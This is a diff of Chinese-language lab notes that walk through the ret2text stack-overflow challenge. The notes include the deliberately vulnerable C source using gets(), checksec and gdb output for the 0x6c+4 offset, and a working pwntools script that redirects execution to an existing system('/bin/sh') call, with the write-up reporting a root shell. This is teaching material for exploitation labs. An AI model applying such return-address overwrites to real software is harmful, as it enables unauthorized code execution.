@@ -50,73 +50,121 @@
 
 ---
 
+```{=latex}
+\newpage
+```
+
 ## 2. ret2text：第一次栈溢出
 
-这一章用最简单的一道题把完整链路走一遍：**看清目标程序 → 理解栈帧 → 算出偏移 → 确认防护 → 拼出 payload → 验证拿到 shell**。后面六道题只在这条链上换零件，基础不再重复。
+### 2.1 我拿到的是啥：一个目录，三个文件
 
-### 2.1 统一的分析流程
+讲义发下来的是 `challenges/ret2text/` 这个目录，里面只有一个源码、一个编译好的程序、一个 5 行的脚本：
 
-每道题我都按同一个流程做，录屏也是这个顺序：
+| 文件 | 是什么 | 拿它干什么 |
+| --- | --- | --- |
+| `ret2text.c` | 495 字节的 C 源码 | 看漏洞在哪、程序里已经有什么现成的东西 |
+| `ret2text` | 10 KB 的 32 位 ELF | 真正要打的程序 |
+| `exploit.py` | 讲义给的 5 行脚本 | 只需要填两个数：偏移、目标地址 |
 
-1. `pwn checksec` 看保护 → 决定能"写 shellcode"还是只能 ROP、地址能不能写死；
-2. 反汇编看漏洞函数（`gets` / `strncpy` / `read`）与缓冲区位置 → 算偏移；
-3. 找"要素"：`system` 有吗？`"/bin/sh"` 有吗？`syscall/int 0x80` 有吗？gadget 有吗？
-   缺什么就补什么（写字符串 / 泄露 libc / 伪造重定位）；
-4. 拼 payload → `process()` 起靶程序 → `sendline` → `interactive()` 拿 shell；
-5. 用 `PROVE=1` 自动执行 `id`，把结果写进 `evidence/`，保证"不是看起来像成功"。
+源码原文：
 
-`scripts/recon.sh` 把第 1~3 步的所有证据一次性打出来（存 `evidence/recon.log`）。
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <time.h>
 
----
+void secure(void)
+{
+    int secretcode, input;
+    srand(time(NULL));
 
-### 2.2 第一步：看清目标程序
+    secretcode = rand();
+    scanf("%d", &input);
+    if(input == secretcode)
+        system("/bin/sh");
+}
 
-拿到一个二进制，先回答三个问题：**开了哪些防护**、**漏洞在哪**、**程序里已经有什么现成的"要素"**。
+int main(void)
+{
+    setvbuf(stdout, 0LL, 2, 0LL);
+    setvbuf(stdin, 0LL, 1, 0LL);
 
-**保护**：Partial RELRO / No canary / **NX enabled** / No PIE。
+    char buf[100];
 
-**漏洞**：
+    printf("There is something amazing here, do you know anything?\n");
+    gets(buf);
+    printf("Maybe I will tell you next time !");
+
+    return 0;
+}
+```
+
+先看它是个什么程序：
+
+```
+$ file challenges/ret2text/ret2text
+ret2text: ELF 32-bit LSB executable, Intel 80386, version 1 (SYSV), dynamically linked,
+          interpreter /lib/ld-linux.so.2, for GNU/Linux 2.6.24, not stripped
+
+$ pwn checksec challenges/ret2text/ret2text
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+```
+
+讲义给的脚本（原文，一行不多）：
+
+```python
+#!/usr/bin/env python
+from pwn import *
+
+sh = process('./ret2text')
+target = 0x804863a
+sh.sendline('A' * (0x6c + 4) + p32(target))
+sh.interactive()
+```
+
+**这道题其实只有两个数要确定**：`0x6c + 4`（垃圾要填多长）和 `0x804863a`（返回地址改成什么）。
+下面就把这两个数推出来。
+
+### 2.2 我想干啥：让它执行 `secure()` 里那条 `system("/bin/sh")`
+
+源码里本来就有一条能开 shell 的语句：
 
 ```c
 void secure(void) {
-    ...
-    if (input == secretcode)
-        system("/bin/sh");        // 这段代码本来"不可达"
-}
-int main(void) {
-    char buf[100];
-    gets(buf);                    // ← 溢出点
+    int secretcode, input;
+    srand(time(NULL));
+    secretcode = rand();
+    scanf("%d", &input);
+    if (input == secretcode)      // ← 随机数，正常输入永远猜不中
+        system("/bin/sh");
 }
 ```
 
-`gets` 对应的汇编：
-
-```asm
- 80486a7: lea    0x1c(%esp),%eax
- 80486ae: call   8048460 <gets@plt>
-```
-
-`secure` 里那段现成的 `system("/bin/sh")`：
+`secretcode` 是 `rand()` 出来的，靠输入猜中不现实。但我们**根本不需要进入 `secure()`**——
+只要跳到那条 `system` 调用上就行，它编译出来是：
 
 ```asm
  804863a: movl   $0x8048763,(%esp)   ; 0x8048763 = "/bin/sh"
  8048641: call   8048490 <system@plt>
 ```
 
-要素盘点的结论：程序里有一条现成的 `system("/bin/sh")` 调用序列，藏在 `secure()` 里，正常流程走不到——
-这正是 ret2text 能利用的全部资本。
+于是目标变成一句话：**把 `main` 的返回地址改成 `0x0804863a`**，`main` 一执行 `ret` 就落到这两条指令上，
+`system("/bin/sh")` 直接被调起来。（`0x8048763` 是字符串地址，`objdump -d` 或 `strings -tx` 都能查到。）
 
-### 2.3 第二步：理解栈帧（cdecl 调用约定）
+### 2.3 它为什么能被打：`gets` 与栈帧
+
+`main` 里唯一的漏洞是 `gets(buf)`：它不检查长度，一直写到换行为止，`buf` 之后压着的东西会被全部盖掉。
+"能盖多少"取决于 `buf` 在栈上的位置，所以先要把栈帧搞清楚：
 
 - 参数从右向左压栈，`call` 压入返回地址，`ret` 弹出返回地址；
 - 被调函数的序言是 `push ebp; mov ebp, esp; sub esp, N`，尾声是 `leave; ret`（等价 `mov esp, ebp; pop ebp; ret`）；
-- 参数放在**栈**上而不是寄存器里，这是 32 位与 RISC 的最大区别，也正是"伪造栈帧"能成立的前提。
+- 参数放在**栈**上而不是寄存器里，这是 32 位 cdecl 与 RISC 的最大区别，也正是后面能"伪造栈帧"的前提。
 
 ![x86 函数调用约定：caller 压参、`call` 等价于 `push 返回地址; jmp`，callee 的序言/尾声就是上面三条指令（来源：课件 P15）](figures/lecture-p15-calling.png)
-
-`gets(buf)` 不检查长度，会一路写穿 `buf` → 保存的 ebp → 返回地址，于是"覆盖返回地址"就等于"劫持 `eip`"。
-
-### 2.4 第三步：算出 buf 到返回地址的距离（0x70）
 
 以 `ret2text` 的 `main` 为例：
 
@@ -160,7 +208,7 @@ $1 = 0x40800d28
 (gdb) p/x 0x40800d28 - 0x40800cbc -> 0x6c
 ```
 
-### 2.5 第四步：防护决定了打法
+### 2.4 动手前先看防护：为什么不能写 shellcode
 
 | 机制 | 含义 | 对本题的影响 |
 | --- | --- | --- |
@@ -182,7 +230,7 @@ $1 = 0x40800d28
 
 所以后面每道题的"打法"其实都是同一句话的变体：**先看防护挡住了什么，再决定跳到哪、要不要先泄露、要不要先写数据。**
 
-### 2.6 第五步：拼 payload 并验证
+### 2.5 我干了啥：112 字节垃圾 + 一个地址
 
 **利用**：直接把 `main` 的返回地址改成 `0x0804863a`。这里有一个细节：我们跳进去时 `esp`
 正好指向"返回地址之后"的 payload 数据，`movl $0x8048763,(%esp)` 只是把指针写到 `[esp]`，
@@ -200,7 +248,7 @@ sh.interactive()
 
 **结果**：`id` → `uid=0(root)`，`evidence/verify_all.log` 中标记 `__PWNED_RET2TEXT__`。
 
-### 2.7 小结：这道题教会我们什么
+### 2.6 复盘：这道题教会我们什么
 
 - **劫持 `ret` 就是劫持 `eip`**：栈上的返回地址是一个普通数据槽，溢出能改它，程序就会"跳"过去；
 - **参数天然对齐**：这条 `movl $0x8048763,(%esp); call system` 是现成的调用序列，`call` 会自己把返回地址压栈，
@@ -212,6 +260,8 @@ sh.interactive()
 **一个假返回地址**（ret2libc1）、**字符串从哪来**（ret2libc2）、**libc 基址是多少**（ret2libc3）、
 **连符号都没有时怎么让链接器帮忙**（ret2dlresolve）。
 
+
+---
 
 ---
 
